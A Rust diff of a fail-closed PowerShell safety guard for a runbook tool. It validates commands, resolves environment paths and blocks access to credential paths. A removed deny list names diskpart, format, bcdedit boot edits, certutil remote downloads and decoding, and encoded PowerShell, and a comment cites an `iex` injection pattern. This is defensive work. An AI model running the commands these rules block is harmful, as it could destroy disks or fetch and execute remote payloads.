@@ -20,8 +20,9 @@ impl GuardDecision {
 }
 
 /// Plan-time safety check applied before saving a runbook version.
-/// PowerShell steps undergo full fail-closed structural inspection;
-/// `cmd` steps (copy-only under Option A) are checked against critical destructive redlines.
+/// New runbook plans accept Windows PowerShell 5.1 only (`Shell::Powershell`) and undergo
+/// full fail-closed structural inspection; `Shell::Cmd` is rejected at plan time and retained
+/// only for historical session replay and export compatibility.
 pub fn validate_plan_item(
     item: &RunbookItem,
     plan_level: Level,
@@ -32,7 +33,10 @@ pub fn validate_plan_item(
             GuardDecision::Allow { .. } => Ok(()),
             GuardDecision::Block { reason } => Err(reason),
         },
-        Shell::Cmd => inspect_cmd_redlines(&item.command, kit_root),
+        Shell::Cmd => Err(
+            "新建命令清单仅支持 Windows PowerShell 5.1（shell=\"powershell\"），请改写为 PowerShell 命令；确须 cmd 专属内置命令时直接写入正文并标明终端类型与权限"
+                .into(),
+        ),
     }
 }
 
@@ -77,98 +81,130 @@ pub fn primary_command_stems(command: &str) -> Vec<String> {
     stems
 }
 
-#[derive(Clone, Copy, Debug, PartialEq, Eq)]
-pub(crate) enum BestEffortErrorAction {
-    RemoveItem,
-    OtherCmdlet,
-}
-
-/// Checks whether a command consists solely of PowerShell `Verb-Noun` cmdlets (never invoking
-/// a native binary whose `$LASTEXITCODE` could collide with `$? == $false`) and its final stage
-/// explicitly specifies `-ErrorAction Ignore|SilentlyContinue` (or `-ea`).
-pub(crate) fn best_effort_error_action_cmdlet(command: &str) -> Option<BestEffortErrorAction> {
+/// Special Windows utility exit codes apply only to a single, statically named invocation.
+#[cfg(windows)]
+pub(crate) fn single_native_success_stem(command: &str) -> Option<&'static str> {
     let tokens = tokenize_ps51(command.trim()).ok()?;
-    let mut last_stage: Option<&[Token]> = None;
-    let mut last_stem: Option<String> = None;
-
-    for statement in split_tokens(&tokens, |t| matches!(t, Token::Semicolon)) {
-        if statement.is_empty() {
-            continue;
-        }
-        for stage in split_tokens(statement, |t| matches!(t, Token::Pipe)) {
-            if stage.is_empty() {
-                continue;
-            }
-            let head = stage
-                .iter()
-                .find(|t| !matches!(t, Token::Redirect { .. }))?;
-            let Token::Word {
-                value,
-                quoted: QuoteKind::Unquoted,
-                ..
-            } = head
-            else {
-                return None;
-            };
-            let lower = value.to_ascii_lowercase();
-            let basename = command_basename(&lower);
-            // Require PowerShell `Verb-Noun` cmdlets across every stage so native non-zero exit codes
-            // (e.g. `cmd /c exit 1; Remove-Item ... -ErrorAction Ignore`) are never misclassified.
-            if basename.contains('.') || !basename.contains('-') {
-                return None;
-            }
-            last_stage = Some(stage);
-            last_stem = Some(basename.to_owned());
-        }
-    }
-
-    let stage = last_stage?;
-    let stem = last_stem?;
-    if !stage_ignores_non_terminating_errors(stage) {
+    if !tokens
+        .iter()
+        .all(|token| matches!(token, Token::Word { .. }))
+    {
         return None;
     }
-    Some(if stem == "remove-item" {
-        BestEffortErrorAction::RemoveItem
-    } else {
-        BestEffortErrorAction::OtherCmdlet
-    })
+    let [Token::Word { raw, .. }, ..] = tokens.as_slice() else {
+        return None;
+    };
+    if raw.contains(['$', '\'', '"']) {
+        return None;
+    }
+    let head = raw.to_ascii_lowercase();
+    let basename = command_basename(&head);
+    match basename.strip_suffix(".exe").unwrap_or(basename) {
+        "robocopy" => Some("robocopy"),
+        "dism" | "msiexec" => Some("reboot"),
+        _ => None,
+    }
 }
 
-fn stage_ignores_non_terminating_errors(stage: &[Token]) -> bool {
-    let is_suppressed = |val: &str| {
-        let lower = val.trim().to_ascii_lowercase();
-        matches!(lower.as_str(), "ignore" | "silentlycontinue" | "0" | "4")
-    };
-    let mut i = 0usize;
-    while i < stage.len() {
-        if let Token::Word {
-            value,
-            quoted: QuoteKind::Unquoted,
-            ..
-        } = &stage[i]
-        {
-            let lower = value.to_ascii_lowercase();
-            if let Some(first) = lower.chars().next()
-                && is_ps_dash(first)
-            {
-                let rest = &lower[first.len_utf8()..];
-                if let Some((flag, attached)) = rest.split_once(':') {
-                    if matches!(flag, "erroraction" | "ea") && is_suppressed(attached) {
-                        return true;
-                    }
-                } else if matches!(rest, "erroraction" | "ea")
-                    && let Some(Token::Word {
-                        value: next_val, ..
-                    }) = stage.get(i + 1)
-                    && is_suppressed(next_val)
-                {
-                    return true;
-                }
-            }
-        }
-        i += 1;
+/// Records suppressed errors only for an isolated Remove-Item invocation. Compound
+/// commands, expressions and nonliteral ErrorAction arguments keep their original syntax.
+#[cfg(any(windows, test))]
+pub(crate) fn capture_remove_item_errors(command: &str) -> Option<String> {
+    let command = command.trim();
+    if command.contains(['\r', '\n']) {
+        return None;
     }
-    false
+    let tokens = tokenize_ps51(command).ok()?;
+    let Token::Word { raw: head, .. } = tokens.first()? else {
+        return None;
+    };
+    if !head.eq_ignore_ascii_case("Remove-Item")
+        && !head.eq_ignore_ascii_case(r"Microsoft.PowerShell.Management\Remove-Item")
+    {
+        return None;
+    }
+
+    let mut args = Vec::new();
+    let mut rest = command.strip_prefix(head)?;
+    for token in &tokens[1..] {
+        let Token::Word { raw, .. } = token else {
+            return None;
+        };
+        let arg = rest.trim_start_matches([' ', '\t']);
+        let start = command.len() - arg.len();
+        rest = arg.strip_prefix(raw)?;
+        // Only separated words can be named parameters.
+        args.push((
+            raw.as_str(),
+            start,
+            start > 0 && command.as_bytes()[start - 1].is_ascii_whitespace(),
+        ));
+    }
+    let suppressed = |raw: &str| {
+        let literal = raw
+            .strip_prefix('"')
+            .and_then(|s| s.strip_suffix('"'))
+            .or_else(|| raw.strip_prefix('\'').and_then(|s| s.strip_suffix('\'')))
+            .unwrap_or(raw);
+        matches!(
+            literal.to_ascii_lowercase().as_str(),
+            "ignore" | "silentlycontinue" | "0" | "4"
+        )
+    };
+    let mut replace = None;
+    for (i, &(raw, start, separated)) in args.iter().enumerate() {
+        let Some(first) = raw.chars().next().filter(|&c| separated && is_ps_dash(c)) else {
+            continue;
+        };
+        let flag = &raw[first.len_utf8()..];
+        let (name, attached) = flag
+            .split_once(':')
+            .map_or((flag, None), |(n, v)| (n, Some(v)));
+        let name = name.to_ascii_lowercase();
+        if name == "ev" || (!name.is_empty() && "errorvariable".starts_with(&name)) {
+            return None;
+        }
+        if !matches!(name.as_str(), "erroraction" | "ea") {
+            continue;
+        }
+        let (value, start) = match attached {
+            Some(value) if !value.is_empty() => (value, start + raw.len() - value.len()),
+            _ => {
+                let (value, start, _) = *args.get(i + 1)?;
+                (value, start)
+            }
+        };
+        if !suppressed(value) || replace.is_some() {
+            return None;
+        }
+        replace = Some(start..start + value.len());
+    }
+    let mut captured = command.to_owned();
+    captured.replace_range(replace?, "SilentlyContinue");
+    captured.push_str(" -ErrorVariable __cst_remove_errors");
+    Some(captured)
+}
+
+#[cfg(test)]
+#[test]
+fn runtime_path_rules_check_the_same_environment_the_child_receives() {
+    let kit = Path::new(r"E:\Portable\CstPilot");
+    let command = r#"Remove-Item "$env:LOCALAPPDATA\Cache\*" -Force -ErrorAction Ignore"#;
+    assert!(inspect_powershell(command, Level::Confirm, Some(kit)).is_allowed());
+    for (base, allowed) in [
+        (r"C:\Users\Demo\AppData\Local", true),
+        (r"E:\Portable\CstPilot\.state", false),
+        (r"C:\Windows\System32", false),
+        (r"C:relative", false),
+    ] {
+        let env = [("LOCALAPPDATA".into(), std::ffi::OsString::from(base))];
+        assert_eq!(
+            inspect_with_runbook_environment(command, kit, &env).is_allowed(),
+            allowed,
+            "{base}"
+        );
+    }
+    assert!(!inspect_with_runbook_environment(command, kit, &[]).is_allowed());
 }
 
 /// Pure-Rust fail-closed Windows PowerShell 5.1 lexer and structural safety guard.
@@ -176,6 +212,54 @@ pub fn inspect_powershell(
     command: &str,
     plan_level: Level,
     kit_root: Option<&Path>,
+) -> GuardDecision {
+    inspect_powershell_with_paths(command, plan_level, GuardPaths::static_for(kit_root))
+}
+
+#[cfg(any(windows, test))]
+pub(crate) fn inspect_with_runbook_environment(
+    command: &str,
+    kit_root: &Path,
+    env: &[(String, std::ffi::OsString)],
+) -> GuardDecision {
+    inspect_powershell_with_paths(
+        command,
+        Level::Confirm,
+        GuardPaths {
+            root: Some(kit_root),
+            environment: Some(env),
+        },
+    )
+}
+
+#[derive(Clone, Copy)]
+struct GuardPaths<'a> {
+    root: Option<&'a Path>,
+    environment: Option<&'a [(String, std::ffi::OsString)]>,
+}
+
+impl<'a> GuardPaths<'a> {
+    fn static_for(root: Option<&'a Path>) -> Self {
+        Self {
+            root,
+            environment: None,
+        }
+    }
+
+    fn secret(self, value: &str, quoted: QuoteKind) -> bool {
+        is_kit_secret_path(value, self.root, quoted)
+            || (self.environment.is_some()
+                && quoted != QuoteKind::Single
+                && value.starts_with('$')
+                && expand_safe_env_prefix(&value.replace('/', "\\"), self)
+                    .is_ok_and(|resolved| is_kit_secret_path(&resolved, self.root, quoted)))
+    }
+}
+
+fn inspect_powershell_with_paths(
+    command: &str,
+    plan_level: Level,
+    paths: GuardPaths<'_>,
 ) -> GuardDecision {
     let trimmed = command.trim();
     if trimmed.is_empty() {
@@ -199,13 +283,9 @@ pub fn inspect_powershell(
     let mut requires_confirm = plan_level == Level::Confirm;
     let mut heavy_timeout = false;
 
-    if let Err(reason) = inspect_token_stream(
-        &tokens,
-        kit_root,
-        &mut requires_confirm,
-        &mut heavy_timeout,
-        0,
-    ) {
+    if let Err(reason) =
+        inspect_token_stream(&tokens, paths, &mut requires_confirm, &mut heavy_timeout, 0)
+    {
         return block(reason);
     }
 
@@ -541,7 +621,7 @@ fn read_bare_word(chars: &[char], i: &mut usize, closing: Option<char>) -> Resul
 
 fn inspect_token_stream(
     tokens: &[Token],
-    kit_root: Option<&Path>,
+    paths: GuardPaths<'_>,
     requires_confirm: &mut bool,
     heavy_timeout: &mut bool,
     depth: usize,
@@ -568,7 +648,7 @@ fn inspect_token_stream(
                 stage_idx > 0,
                 &upstream_paths,
                 upstream_has_implicit_source,
-                kit_root,
+                paths,
                 requires_confirm,
                 heavy_timeout,
                 depth,
@@ -613,14 +693,14 @@ fn inspect_stage(
     is_piped_in: bool,
     upstream_paths: &[(String, QuoteKind)],
     upstream_has_implicit_source: bool,
-    kit_root: Option<&Path>,
+    paths: GuardPaths<'_>,
     requires_confirm: &mut bool,
     heavy_timeout: &mut bool,
     depth: usize,
 ) -> Result<StageAuditInfo, String> {
-    check_stage_tokens_global(stage, kit_root)?;
+    check_stage_tokens_global(stage, paths.root)?;
 
-    let cleaned = inspect_and_strip_redirections(stage, kit_root, requires_confirm)?;
+    let cleaned = inspect_and_strip_redirections(stage, paths, requires_confirm)?;
     if cleaned.is_empty() {
         return Err("命令缺少可执行主体".into());
     }
@@ -807,13 +887,13 @@ fn inspect_stage(
 
     match stem {
         "get-childitem" | "gci" | "dir" | "ls" | "get-item" | "gi" => {
-            let paths = extract_path_arguments(args);
-            for (p, q) in &paths {
-                if is_kit_secret_path(p, kit_root, *q) {
+            let source_paths = extract_path_arguments(args);
+            for (p, q) in &source_paths {
+                if paths.secret(p, *q) {
                     return Err("禁止读取工具包敏感配置与凭据目录".into());
                 }
             }
-            produced_paths = Some(paths);
+            produced_paths = Some(source_paths);
         }
         "write-output" | "echo" => {
             produced_paths = Some(extract_path_arguments(args));
@@ -885,7 +965,7 @@ fn inspect_stage(
             }
         }
         "wsl" => {
-            let (confirm, heavy) = inspect_wsl_management(args, kit_root)?;
+            let (confirm, heavy) = inspect_wsl_management(args, paths)?;
             *requires_confirm |= confirm;
             *heavy_timeout |= heavy;
         }
@@ -941,7 +1021,7 @@ fn inspect_stage(
                 .map(String::as_str)
             {
                 Some("save" | "export") => {
-                    check_registry_backup(args, kit_root)?;
+                    check_registry_backup(args, paths)?;
                     *requires_confirm = true;
                 }
                 Some(
@@ -965,7 +1045,7 @@ fn inspect_stage(
                     && !value.starts_with('/')
                     && !value.starts_with('-')
                 {
-                    check_destructive_target_path(value, *quoted, kit_root, false)?;
+                    check_destructive_target_path(value, *quoted, paths, false)?;
                 }
             }
             *requires_confirm = true;
@@ -982,19 +1062,19 @@ fn inspect_stage(
                     ));
                 }
                 for (up, uq) in upstream_paths {
-                    check_destructive_target_path(up, *uq, kit_root, is_rename)?;
+                    check_destructive_target_path(up, *uq, paths, is_rename)?;
                 }
             } else if targets.is_empty() {
                 return Err(format!("{head_val} 必须显式指定目标路径"));
             }
             for (target, q) in &targets {
-                check_destructive_target_path(target, *q, kit_root, is_rename)?;
+                check_destructive_target_path(target, *q, paths, is_rename)?;
             }
             *requires_confirm = true;
         }
         "out-file" | "add-content" | "tee-object" | "tee" => {
             let (target, quoted) = backup_cmdlet_destination(stem, args)?;
-            check_backup_write_target_path(target, quoted, kit_root)?;
+            check_backup_write_target_path(target, quoted, paths)?;
             *requires_confirm = true;
         }
         "clear-recyclebin" => {
@@ -1002,15 +1082,15 @@ fn inspect_stage(
         }
         "copy-item" | "cp" | "cpi" => {
             let (dst, quoted) = backup_cmdlet_destination(stem, args)?;
-            check_backup_write_target_path(dst, quoted, kit_root)?;
-            if is_inside_kit_artifacts(dst, kit_root) && Path::new(dst).is_dir() {
+            check_backup_write_target_path(dst, quoted, paths)?;
+            if is_inside_kit_artifacts(dst, paths.root) && Path::new(dst).is_dir() {
                 return Err("Copy-Item 须指定备份文件名，不能使用工具包目录作为目标".into());
             }
             *requires_confirm = true;
         }
         "get-content" | "gc" | "cat" | "type" | "select-string" | "sls" => {
             for (target, q) in extract_path_arguments(args) {
-                if is_kit_secret_path(&target, kit_root, q) {
+                if paths.secret(&target, q) {
                     return Err("禁止读取工具包敏感配置与凭据目录".into());
                 }
             }
@@ -1042,7 +1122,7 @@ fn inspect_stage(
             let destructive_mode = arg_lowers.iter().any(|a| a == "/mir" || a == "/purge");
             if destructive_mode {
                 if let Some((dst, dq)) = positional.get(1) {
-                    check_destructive_target_path(dst, *dq, kit_root, false)?;
+                    check_destructive_target_path(dst, *dq, paths, false)?;
                 }
                 *requires_confirm = true;
             }
@@ -1053,7 +1133,7 @@ fn inspect_stage(
         "new-item" => {
             if arg_lowers.iter().any(|a| a == "directory") {
                 let (dst, quoted) = backup_cmdlet_destination(stem, args)?;
-                check_backup_write_target_path(dst, quoted, kit_root)?;
+                check_backup_write_target_path(dst, quoted, paths)?;
                 *requires_confirm = true;
             }
             if arg_lowers
@@ -1155,20 +1235,14 @@ fn inspect_stage(
                 inspect_script_block(
                     stem,
                     inner,
-                    kit_root,
+                    paths,
                     requires_confirm,
                     heavy_timeout,
                     depth + 1,
                 )?;
             }
             Token::Paren(inner) => {
-                inspect_paren_expression(
-                    inner,
-                    kit_root,
-                    requires_confirm,
-                    heavy_timeout,
-                    depth + 1,
-                )?;
+                inspect_paren_expression(inner, paths, requires_confirm, heavy_timeout, depth + 1)?;
             }
             _ => {}
         }
@@ -1216,7 +1290,7 @@ fn has_ternary_operator(stage: &[&Token], is_piped_in: bool) -> bool {
 
 fn inspect_paren_expression(
     inner: &[Token],
-    kit_root: Option<&Path>,
+    paths: GuardPaths<'_>,
     requires_confirm: &mut bool,
     heavy_timeout: &mut bool,
     depth: usize,
@@ -1227,7 +1301,7 @@ fn inspect_paren_expression(
     if inner.is_empty() {
         return Ok(());
     }
-    check_stage_tokens_global(inner, kit_root)?;
+    check_stage_tokens_global(inner, paths.root)?;
 
     // Split on `;` and `|`. Any stage > 0 in a pipeline MUST pass full `inspect_stage`
     // (blocks `('calc' | iex)` and `(1 | ForEach-Object { cmd /c ... })`).
@@ -1256,7 +1330,7 @@ fn inspect_paren_expression(
                         Token::Paren(sub) => {
                             inspect_paren_expression(
                                 sub,
-                                kit_root,
+                                paths,
                                 requires_confirm,
                                 heavy_timeout,
                                 depth + 1,
@@ -1265,7 +1339,7 @@ fn inspect_paren_expression(
                         Token::Block(sub) => {
                             inspect_token_stream(
                                 sub,
-                                kit_root,
+                                paths,
                                 requires_confirm,
                                 heavy_timeout,
                                 depth + 1,
@@ -1286,7 +1360,7 @@ fn inspect_paren_expression(
                     stage_idx > 0,
                     &upstream_paths,
                     upstream_implicit,
-                    kit_root,
+                    paths,
                     requires_confirm,
                     heavy_timeout,
                     depth + 1,
@@ -1326,7 +1400,7 @@ fn is_pure_value_stage(stage: &[Token]) -> bool {
 fn inspect_script_block(
     host_cmd: &str,
     inner: &[Token],
-    kit_root: Option<&Path>,
+    paths: GuardPaths<'_>,
     requires_confirm: &mut bool,
     heavy_timeout: &mut bool,
     depth: usize,
@@ -1334,7 +1408,7 @@ fn inspect_script_block(
     if inner.is_empty() {
         return Ok(());
     }
-    check_stage_tokens_global(inner, kit_root)?;
+    check_stage_tokens_global(inner, paths.root)?;
 
     let is_filter_cmd = matches!(
         host_cmd,
@@ -1351,7 +1425,7 @@ fn inspect_script_block(
         return Ok(());
     }
 
-    inspect_token_stream(inner, kit_root, requires_confirm, heavy_timeout, depth)
+    inspect_token_stream(inner, paths, requires_confirm, heavy_timeout, depth)
 }
 
 fn is_simple_filter_expression(tokens: &[Token]) -> bool {
@@ -1534,7 +1608,7 @@ fn contains_dangerous_type_literal(raw_lower: &str) -> bool {
 
 fn inspect_and_strip_redirections<'a>(
     stage: &'a [Token],
-    kit_root: Option<&Path>,
+    paths: GuardPaths<'_>,
     requires_confirm: &mut bool,
 ) -> Result<Vec<&'a Token>, String> {
     let mut out = Vec::with_capacity(stage.len());
@@ -1552,7 +1626,7 @@ fn inspect_and_strip_redirections<'a>(
                 return Err("重定向目标必须是明确的路径或 $null".into());
             };
             if !value.eq_ignore_ascii_case("$null") {
-                check_backup_write_target_path(value, *quoted, kit_root)?;
+                check_backup_write_target_path(value, *quoted, paths)?;
                 *requires_confirm = true;
             }
             i += 2;
@@ -1832,16 +1906,16 @@ fn canonicalize_windows_path(raw: &str) -> Result<String, String> {
 fn check_destructive_target_path(
     raw: &str,
     quoted: QuoteKind,
-    kit_root: Option<&Path>,
+    paths: GuardPaths<'_>,
     is_rename: bool,
 ) -> Result<(), String> {
-    check_target_path_inner(raw, quoted, kit_root, is_rename, false)
+    check_target_path_inner(raw, quoted, paths, is_rename, false)
 }
 
 fn check_backup_write_target_path(
     raw: &str,
     quoted: QuoteKind,
-    kit_root: Option<&Path>,
+    paths: GuardPaths<'_>,
 ) -> Result<(), String> {
     let raw = raw.trim();
     let local_path = |p: &str| {
@@ -1852,7 +1926,7 @@ fn check_backup_write_target_path(
     };
     let suffix = if quoted != QuoteKind::Single && raw.starts_with('$') {
         // Validate interpolation before inspecting or resolving the Windows path.
-        expand_safe_env_prefix(&raw.replace('/', "\\"))?
+        expand_safe_env_prefix(&raw.replace('/', "\\"), paths)?
     } else {
         raw.to_owned()
     };
@@ -1865,9 +1939,9 @@ fn check_backup_write_target_path(
     {
         return Err("备份目标须为明确的本机绝对路径（须以盘符或 $env:USERPROFILE / $env:TEMP 开头，如 C:\\Temp\\backup.txt），不得包含通配符、备用数据流或设备路径".into());
     }
-    check_target_path_inner(raw, quoted, kit_root, false, true)?;
-    if is_inside_kit_artifacts(&suffix, kit_root) {
-        check_artifact_backing_path(&suffix, kit_root.expect("verified kit root"))?;
+    check_target_path_inner(raw, quoted, paths, false, true)?;
+    if is_inside_kit_artifacts(&suffix, paths.root) {
+        check_artifact_backing_path(&suffix, paths.root.expect("verified kit root"))?;
     }
     Ok(())
 }
@@ -1906,7 +1980,7 @@ fn check_artifact_backing_path(path: &str, root: &Path) -> Result<(), String> {
 fn check_target_path_inner(
     raw: &str,
     quoted: QuoteKind,
-    kit_root: Option<&Path>,
+    paths: GuardPaths<'_>,
     is_rename: bool,
     allow_kit_artifacts: bool,
 ) -> Result<(), String> {
@@ -1920,15 +1994,15 @@ fn check_target_path_inner(
         return Err(format!("命中盘根或空路径删除红线（{trimmed}）"));
     }
 
-    let blocked_in_kit = is_inside_kit_root(&norm, kit_root)
-        && !(allow_kit_artifacts && is_inside_kit_artifacts(&norm, kit_root));
-    if is_kit_secret_path(&norm, kit_root, quoted) || blocked_in_kit {
+    let blocked_in_kit = is_inside_kit_root(&norm, paths.root)
+        && !(allow_kit_artifacts && is_inside_kit_artifacts(&norm, paths.root));
+    if is_kit_secret_path(&norm, paths.root, quoted) || blocked_in_kit {
         return Err("禁止删除或修改工具包自身目录与凭据文件".into());
     }
 
     // Only expand `$` variables when PowerShell would expand them (not inside single quotes).
     if quoted != QuoteKind::Single && norm.contains('$') {
-        norm = expand_safe_env_prefix(&norm)?;
+        norm = expand_safe_env_prefix(&norm, paths)?;
         if norm.contains('$') {
             return Err("删除路径包含未解析变量，存在误删根目录风险".into());
         }
@@ -1942,9 +2016,9 @@ fn check_target_path_inner(
 
     // Re-canonicalize after env expansion and re-check kit root!
     norm = canonicalize_windows_path(&norm)?;
-    let blocked_in_kit = is_inside_kit_root(&norm, kit_root)
-        && !(allow_kit_artifacts && is_inside_kit_artifacts(&norm, kit_root));
-    if is_kit_secret_path(&norm, kit_root, quoted) || blocked_in_kit {
+    let blocked_in_kit = is_inside_kit_root(&norm, paths.root)
+        && !(allow_kit_artifacts && is_inside_kit_artifacts(&norm, paths.root));
+    if is_kit_secret_path(&norm, paths.root, quoted) || blocked_in_kit {
         return Err("禁止删除或修改工具包自身目录与凭据文件".into());
     }
 
@@ -2153,7 +2227,7 @@ fn has_percent_env_token(path: &str) -> bool {
     false
 }
 
-fn expand_safe_env_prefix(path: &str) -> Result<String, String> {
+fn expand_safe_env_prefix(path: &str, paths: GuardPaths<'_>) -> Result<String, String> {
     const SAFE_ENVS: &[(&str, &str)] = &[
         ("$env:temp", r"C:\Users\CurrentUser\AppData\Local\Temp"),
         ("$env:tmp", r"C:\Users\CurrentUser\AppData\Local\Temp"),
@@ -2187,6 +2261,46 @@ fn expand_safe_env_prefix(path: &str) -> Result<String, String> {
         if lower.starts_with(prefix) {
             let rest = &path[prefix.len()..];
             if rest.is_empty() || rest.starts_with('\\') {
+                let actual;
+                let replacement = if let Some(env) = paths.environment {
+                    let key = prefix
+                        .trim_start_matches(['$', '{'])
+                        .trim_start_matches("env:")
+                        .trim_end_matches('}');
+                    let val = env
+                        .iter()
+                        .find(|(name, _)| name.eq_ignore_ascii_case(key))
+                        .and_then(|(_, value)| value.to_str())
+                        .filter(|value| {
+                            let b = value.as_bytes();
+                            b.len() >= 2
+                                && b[0].is_ascii_alphabetic()
+                                && b[1] == b':'
+                                && (key == "systemdrive" && b.len() == 2
+                                    || b.get(2).is_some_and(|c| matches!(c, b'\\' | b'/')))
+                        })
+                        .ok_or("Runbook 路径变量缺失或未指向本机绝对路径。")?;
+                    let canonical = if val.len() > 2 {
+                        std::fs::canonicalize(val)
+                            .ok()
+                            .map(|p| cst_os::strip_windows_verbatim_prefix(&p))
+                    } else {
+                        None
+                    };
+                    actual = canonical
+                        .as_deref()
+                        .and_then(Path::to_str)
+                        .unwrap_or(val)
+                        .replace('/', "\\");
+                    if actual.contains(['%', '$', '*', '?', '[', ']', '\0'])
+                        || actual.starts_with(r"\\")
+                    {
+                        return Err("Runbook 路径变量包含未解析内容或指向网络路径。".into());
+                    }
+                    actual.trim_end_matches('\\')
+                } else {
+                    replacement
+                };
                 return Ok(format!("{replacement}{rest}"));
             }
         }
@@ -2358,10 +2472,7 @@ fn is_local_task_query(args: &[&Token]) -> bool {
     true
 }
 
-fn inspect_wsl_management(
-    args: &[&Token],
-    kit_root: Option<&Path>,
-) -> Result<(bool, bool), String> {
+fn inspect_wsl_management(args: &[&Token], paths: GuardPaths<'_>) -> Result<(bool, bool), String> {
     let words = literal_native_args(args, false).unwrap_or_default();
     let flags: Vec<_> = words.iter().map(String::as_str).collect();
     let operand = |s: &str| !s.starts_with(['-', '/']);
@@ -2369,7 +2480,7 @@ fn inspect_wsl_management(
         let Token::Word { value, quoted, .. } = args[idx] else {
             unreachable!()
         };
-        check_backup_write_target_path(value, *quoted, kit_root)
+        check_backup_write_target_path(value, *quoted, paths)
     };
     match flags.as_slice() {
         ["--status" | "--version" | "-v" | "--help" | "-h"] => Ok((false, false)),
@@ -2436,7 +2547,7 @@ fn inspect_wsl_management(
     }
 }
 
-fn check_registry_backup(args: &[&Token], kit_root: Option<&Path>) -> Result<(), String> {
+fn check_registry_backup(args: &[&Token], paths: GuardPaths<'_>) -> Result<(), String> {
     let words = literal_native_args(args, true).unwrap_or_default();
     let [_, key, _, flags @ ..] = words.as_slice() else {
         return Err("注册表备份须指定明确的子键和文件路径".into());
@@ -2465,7 +2576,7 @@ fn check_registry_backup(args: &[&Token], kit_root: Option<&Path>) -> Result<(),
                 .iter()
                 .all(|s| !s.is_empty() && !s.contains(['/', '$']))
             {
-                return registry_backup_destination(args, kit_root);
+                return registry_backup_destination(args, paths);
             }
         }
         ["hklm" | "hkey_local_machine", "system", ..] => {}
@@ -2486,170 +2597,18 @@ fn check_registry_backup(args: &[&Token], kit_root: Option<&Path>) -> Result<(),
             .iter()
             .all(|s| !s.is_empty() && !s.contains(['/', '$'])) =>
         {
-            return registry_backup_destination(args, kit_root);
+            return registry_backup_destination(args, paths);
         }
         _ => {}
     }
     Err("禁止导出注册表根、凭据配置单元或其上级键；仅支持明确的本地非敏感子键".into())
 }
 
-fn registry_backup_destination(args: &[&Token], kit_root: Option<&Path>) -> Result<(), String> {
+fn registry_backup_destination(args: &[&Token], paths: GuardPaths<'_>) -> Result<(), String> {
     let Token::Word { value, quoted, .. } = args[2] else {
         unreachable!()
     };
-    check_backup_write_target_path(value, *quoted, kit_root)
-}
-
-/// Tokenized plan-time redline validation for copy-only `cmd` steps.
-fn inspect_cmd_redlines(command: &str, kit_root: Option<&Path>) -> Result<(), String> {
-    let trimmed = command.trim();
-    if trimmed.is_empty() {
-        return Err("命令不能为空".into());
-    }
-    let tokens = split_cmd_tokens(trimmed);
-    if tokens.is_empty() {
-        return Err("命令不能为空".into());
-    }
-    let lowers: Vec<String> = tokens.iter().map(|t| t.to_ascii_lowercase()).collect();
-
-    // Check every command segment split on `&`, `&&`, `||`, `|`.
-    for segment in lowers.split(|t| matches!(t.as_str(), "&" | "&&" | "||" | "|")) {
-        let Some(head) = segment.first() else {
-            continue;
-        };
-        let basename = command_basename(head);
-        let stem = basename
-            .strip_suffix(".exe")
-            .or_else(|| basename.strip_suffix(".com"))
-            .unwrap_or(basename);
-        let args = &segment[1..];
-
-        match stem {
-            "diskpart" => return Err("命中高危磁盘破坏红线（diskpart）".into()),
-            "format" => return Err("命中高危磁盘格式化红线（format）".into()),
-            "bcdedit" => {
-                if args.iter().any(|a| {
-                    a == "/delete"
-                        || a == "/import"
-                        || a == "/createstore"
-                        || a == "testsigning"
-                        || a == "nointegritychecks"
-                }) {
-                    return Err("命中启动配置删除红线（bcdedit）".into());
-                }
-            }
-            "certutil" => {
-                if args.iter().any(|a| {
-                    a.contains("urlcache")
-                        || a.contains("decode")
-                        || a.contains("http://")
-                        || a.contains("https://")
-                }) {
-                    return Err("禁止使用 certutil 下载远程文件或解码载荷".into());
-                }
-            }
-            "powershell" | "pwsh" => {
-                if args.iter().any(|a| {
-                    matches!(
-                        a.as_str(),
-                        "-e" | "-ec" | "-enc" | "-encodedcommand" | "/e" | "/enc"
-                    )
-                }) {
-                    return Err("禁止在 cmd 中嵌套编码 PowerShell 命令".into());
-                }
-            }
-            "rd" | "rmdir" | "del" | "erase" => {
-                for a in args {
-                    if !a.starts_with('/') {
-                        check_destructive_target_path(a, QuoteKind::Double, kit_root, false)?;
-                    }
-                }
-            }
-            "mklink" => {
-                for a in args {
-                    if !a.starts_with('/') {
-                        let norm = canonicalize_windows_path(a)
-                            .unwrap_or_else(|_| a.clone())
-                            .to_ascii_lowercase();
-                        for forbidden in [
-                            "\\windows\\installer",
-                            "\\windows\\winsxs",
-                            "\\program files\\windowsapps",
-                            "\\programdata",
-                        ] {
-                            if norm.ends_with(forbidden) || norm.contains(&format!("{forbidden}\\"))
-                            {
-                                return Err(format!(
-                                    "禁止使用 mklink 迁移系统关键目录（{forbidden}）"
-                                ));
-                            }
-                        }
-                    }
-                }
-            }
-            _ => {}
-        }
-    }
-
-    for tok in &tokens {
-        let lower = tok.to_ascii_lowercase();
-        if lower.contains("winsxs") {
-            return Err("命中系统核心目录操作红线（WinSxS）".into());
-        }
-        if lower.contains("system volume information") {
-            return Err("命中系统核心目录操作红线（System Volume Information）".into());
-        }
-        if is_kit_secret_path(tok, kit_root, QuoteKind::Double) {
-            return Err("禁止访问工具包敏感配置与凭据目录".into());
-        }
-    }
-
-    Ok(())
-}
-
-fn split_cmd_tokens(input: &str) -> Vec<String> {
-    let chars: Vec<char> = input.chars().collect();
-    let mut out = Vec::new();
-    let mut i = 0usize;
-    while i < chars.len() {
-        while i < chars.len() && chars[i].is_whitespace() {
-            i += 1;
-        }
-        if i >= chars.len() {
-            break;
-        }
-        if matches!(chars[i], '&' | '|') {
-            if i + 1 < chars.len() && chars[i + 1] == chars[i] {
-                out.push(chars[i..i + 2].iter().collect());
-                i += 2;
-            } else {
-                out.push(chars[i].to_string());
-                i += 1;
-            }
-            continue;
-        }
-        let mut buf = String::new();
-        let mut in_quotes = false;
-        while i < chars.len() {
-            let c = chars[i];
-            if c == '"' {
-                in_quotes = !in_quotes;
-                i += 1;
-                continue;
-            }
-            if !in_quotes && (c.is_whitespace() || matches!(c, '&' | '|' | '>' | '<')) {
-                break;
-            }
-            buf.push(c);
-            i += 1;
-        }
-        if !buf.is_empty() {
-            out.push(buf);
-        } else if i < chars.len() && matches!(chars[i], '>' | '<') {
-            i += 1;
-        }
-    }
-    out
+    check_backup_write_target_path(value, *quoted, paths)
 }
 
 #[cfg(test)]
@@ -2953,38 +2912,17 @@ mod tests {
     }
 
     #[test]
-    fn option_a_and_cmd_redlines() {
-        let ok_cmd = RunbookItem {
-            summary: "创建目录联接".into(),
-            command: r#"mklink /J "C:\a" "D:\a""#.into(),
